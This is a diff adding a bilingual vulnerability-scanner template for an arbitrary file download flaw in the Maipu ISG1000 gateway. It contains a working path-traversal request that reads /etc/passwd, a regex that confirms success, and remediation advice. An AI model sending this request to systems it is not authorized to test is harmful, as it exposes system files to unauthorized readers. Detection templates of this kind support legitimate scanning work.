@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-maipu-isg1000-filedownload
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/webui/?g=sys_dia_data_down&file_name=../etc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "file_name 参数未过滤，目录穿越读取 /etc/passwd"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 迈普ISG1000
+Lang:
+  - java
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 迈普 ISG1000安全网关 任意文件下载漏洞
+    Description: |
+      迈普 ISG1000 安全网关 /webui/?g=sys_dia_data_down 的 file_name 参数未做路径校验，可穿越读取系统任意文件。
+      判定依据：读取 /etc/passwd 时响应包含 root:x:0:0 格式记录。
+      已知边界：文件系统布局差异可能导致漏报。
+    Solution: |
+      对 file_name 参数做白名单校验；限制诊断下载功能的外部访问。
+  en:
+    Name: Maipu ISG1000 Gateway Arbitrary File Download
+    Description: |
+      The file_name parameter of sys_dia_data_down lacks validation, allowing path traversal. Detection: reading /etc/passwd returns a record like root:x:0:0.
+      Known limits: filesystem layout differences may cause misses.
+    Solution: |
+      Whitelist the file_name parameter; restrict the diagnostic download feature.
